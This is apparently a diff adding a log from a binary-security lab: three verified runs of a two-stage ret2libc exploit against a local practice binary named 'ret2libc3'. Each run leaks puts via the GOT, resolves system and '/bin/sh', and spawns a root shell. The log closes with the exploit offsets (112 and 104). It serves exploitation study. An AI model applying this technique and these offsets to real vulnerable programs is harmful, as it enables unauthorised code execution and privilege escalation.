@@ -1,0 +1,48 @@
+[non-interactive verification: python3 verify.py, ASLR = 2]
+--- run 1 ---
+[x] Starting local process './ret2libc3'
+[+] Starting local process './ret2libc3': pid 1811
+[*] leaked puts = 0xf7d76fa0
+[*] libc base   = 0xf7cff000
+[*] system = 0xf7d4f420, "/bin/sh" = 0xf7ec2de8
+PWNED
+uid=0(root) gid=0(root) groups=0(root)
+x86_64
+/mnt/e/projects/BinarySecurityLab/experiments/06_ret2libc3
+
+[verify] libc_base = 0xf7cff000, system = 0xf7d4f420, binsh = 0xf7ec2de8, result = OK
+[*] Process './ret2libc3' stopped with exit code -11 (SIGSEGV) (pid 1811)
+[exit 0]
+--- run 2 ---
+[x] Starting local process './ret2libc3'
+[+] Starting local process './ret2libc3': pid 1822
+[*] leaked puts = 0xf7dd4fa0
+[*] libc base   = 0xf7d5d000
+[*] system = 0xf7dad420, "/bin/sh" = 0xf7f20de8
+PWNED
+uid=0(root) gid=0(root) groups=0(root)
+x86_64
+/mnt/e/projects/BinarySecurityLab/experiments/06_ret2libc3
+
+[verify] libc_base = 0xf7d5d000, system = 0xf7dad420, binsh = 0xf7f20de8, result = OK
+[*] Process './ret2libc3' stopped with exit code -11 (SIGSEGV) (pid 1822)
+[exit 0]
+--- run 3 ---
+[x] Starting local process './ret2libc3'
+[+] Starting local process './ret2libc3': pid 1831
+[*] leaked puts = 0xf7d25fa0
+[*] libc base   = 0xf7cae000
+[*] system = 0xf7cfe420, "/bin/sh" = 0xf7e71de8
+PWNED
+uid=0(root) gid=0(root) groups=0(root)
+x86_64
+/mnt/e/projects/BinarySecurityLab/experiments/06_ret2libc3
+
+[verify] libc_base = 0xf7cae000, system = 0xf7cfe420, binsh = 0xf7e71de8, result = OK
+[*] Process './ret2libc3' stopped with exit code -11 (SIGSEGV) (pid 1831)
+[exit 0]
+
+[conclusion]
+Every run: stage-1 leak puts@got (offset 112) -> return to main;
+stage-2 ret2system (offset 104!) with libc-resolved system and "/bin/sh".
+The different stage-2 offset is because main was re-entered via ret, not call.
